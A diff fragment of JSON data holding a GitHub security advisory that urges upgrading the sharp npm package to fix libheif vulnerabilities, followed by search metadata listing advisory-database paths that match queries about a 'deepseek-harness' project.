+      "description": "### Impact\nA number of vulnerabilities, two rated as \"Critical\" severity using CVSSv3, have been discovered and fixed in the upstream libheif dependency. These can lead to possible remote code execution (RCE) on glibc-based Linux when run under certain conditions.\n\nThe attack vector for these claims to be \"network\" however sharp does not provide any networking features so this vulnerability is down-rated to a \"High\" severity using CVSSv4 but please note its Subsequent System Impact.\n\nThose processing untrusted input with versions of sharp prior to 0.35.4 are affected.\n\n### Patches\n\n#### Using prebuilt binaries provided by sharp?\n\nMost people rely on the prebuilt binaries provided by sharp.\n\nPlease upgrade sharp to the latest version, currently 0.35.4, which provides libheif 1.23.2.\n\n#### Using a globally-installed libheif?\n\nPlease ensure you are using the latest libheif 1.23.2.\n\n### Workarounds\nAdd the following to your code to prevent sharp from decoding AVIF images.\n```js\nsharp.block({ operation: [\"VipsForeignLoadHeif\"] });\n```\n\nEnsure you are using a `node` executable binary compiled as a Position Independent Executable (PIE). Most Linux package managers already do this for protection against RCE however be warned that the \"official\" Node.js binaries do not.\n\n### References\n- [CVE-2026-84383](https://github.com/strukturag/libheif/security/advisories/GHSA-g89c-p67h-r497)\n- https://github.com/strukturag/libheif/security/advisories/GHSA-2jg2-4ch7-h545",
+      "severity": "high",
+      "cvss": {
+        "vector_string": null,
+        "score": null
+      },
+      "cwe_ids": [],
+      "published_at": "2026-09-08T21:25:11Z",
+      "updated_at": "2026-09-08T21:25:12Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "sharp"
+          },
+          "vulnerable_version_range": "< 0.35.4",
+          "first_patched_version": "0.35.4"
+        }
+      ],
+      "references": [
+        "https://github.com/lovell/sharp/security/advisories/GHSA-rgj7-g3m4-5g8c",
+        "https://github.com/strukturag/libheif/security/advisories/GHSA-2jg2-4ch7-h545",
+        "https://github.com/strukturag/libheif/security/advisories/GHSA-g89c-p67h-r497",
+        "https://github.com/lovell/sharp/releases/tag/v0.35.4",
+        "https://github.com/advisories/GHSA-rgj7-g3m4-5g8c"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-rgj7-g3m4-5g8c"
+    }
+  },
+  "discovery": {
+    "queries": [
+      {
+        "query": "\"@deepseek-ai\" repo:github/advisory-database",
+        "total_count": 1,
+        "paths": [
+          "advisories/github-reviewed/2026/09/GHSA-8m2g-8cgm-3vcp/GHSA-8m2g-8cgm-3vcp.json"
+        ]
+      },
+      {
+        "query": "\"deepseek-harness\" repo:github/advisory-database",
+        "total_count": 10,
+        "paths": [
+          "advisories/unreviewed/2026/10/GHSA-wc99-rg5g-w3c8/GHSA-wc99-rg5g-w3c8.json",
+          "advisories/unreviewed/2026/12/GHSA-57f4-hq9x-xg3f/GHSA-57f4-hq9x-xg3f.json",
+          "advisories/unreviewed/2026/12/GHSA-pcwh-62r9-5qxh/GHSA-pcwh-62r9-5qxh.json",
+          "advisories/unreviewed/2026/09/GHSA-23q9-h232-4q79/GHSA-23q9-h232-4q79.json",
+          "advisories/unreviewed/2026/09/GHSA-rh7q-h525-wx9f/GHSA-rh7q-h525-wx9f.json",
+          "advisories/unreviewed/2026/10/GHSA-5mvr-2xwh-9v9q/GHSA-5mvr-2xwh-9v9q.json",
+          "advisories/unreviewed/2026/11/GHSA-h3m7-c9pq-7995/GHSA-h3m7-c9pq-7995.json",
+          "advisories/unreviewed/2026/09/GHSA-vcc3-4jvw-qx89/GHSA-vcc3-4jvw-qx89.json",
+          "advisories/unreviewed/2026/09/GHSA-m9ww-cpfc-8cf2/GHSA-m9ww-cpfc-8cf2.json",
+          "advisories/github-reviewed/2026/09/GHSA-8m2g-8cgm-3vcp/GHSA-8m2g-8cgm-3vcp.json"
+        ]
+      },
+      {
+        "query": "\"dsh-\" repo:github/advisory-database",
+        "total_count": 4,
+        "paths": [
+          "advisories/unreviewed/2026/10/GHSA-wc99-rg5g-w3c8/GHSA-wc99-rg5g-w3c8.json",
+          "advisories/unreviewed/2026/12/GHSA-57f4-hq9x-xg3f/GHSA-57f4-hq9x-xg3f.json",
+          "advisories/unreviewed/2026/11/GHSA-h3m7-c9pq-7995/GHSA-h3m7-c9pq-7995.json",
+          "advisories/github-reviewed/2026/09/GHSA-8m2g-8cgm-3vcp/GHSA-8m2g-8cgm-3vcp.json"
+        ]
+      }
+    ],
+    "paths": {
+      "advisories/github-reviewed/2026/09/GHSA-8m2g-8cgm-3vcp/GHSA-8m2g-8cgm-3vcp.json": {
+        "reviewed": true
+      },
+      "advisories/unreviewed/2026/10/GHSA-wc99-rg5g-w3c8/GHSA-wc99-rg5g-w3c8.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/12/GHSA-57f4-hq9x-xg3f/GHSA-57f4-hq9x-xg3f.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/12/GHSA-pcwh-62r9-5qxh/GHSA-pcwh-62r9-5qxh.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/09/GHSA-23q9-h232-4q79/GHSA-23q9-h232-4q79.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/09/GHSA-rh7q-h525-wx9f/GHSA-rh7q-h525-wx9f.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/10/GHSA-5mvr-2xwh-9v9q/GHSA-5mvr-2xwh-9v9q.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/11/GHSA-h3m7-c9pq-7995/GHSA-h3m7-c9pq-7995.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/09/GHSA-vcc3-4jvw-qx89/GHSA-vcc3-4jvw-qx89.json": {
+        "reviewed": false
+      },
+      "advisories/unreviewed/2026/09/GHSA-m9ww-cpfc-8cf2/GHSA-m9ww-cpfc-8cf2.json": {
+        "reviewed": false
+      }
+    },
+    "reviewed": {
+      "GHSA-8m2g-8cgm-3vcp": true,
+      "GHSA-wc99-rg5g-w3c8": false,
+      "GHSA-57f4-hq9x-xg3f": false,
+      "GHSA-pcwh-62r9-5qxh": false,
+      "GHSA-23q9-h232-4q79": false,
+      "GHSA-rh7q-h525-wx9f": false,
+      "GHSA-5mvr-2xwh-9v9q": false,
+      "GHSA-h3m7-c9pq-7995": false,
+      "GHSA-vcc3-4jvw-qx89": false,
+      "GHSA-m9ww-cpfc-8cf2": false
+    }
+  }
+}
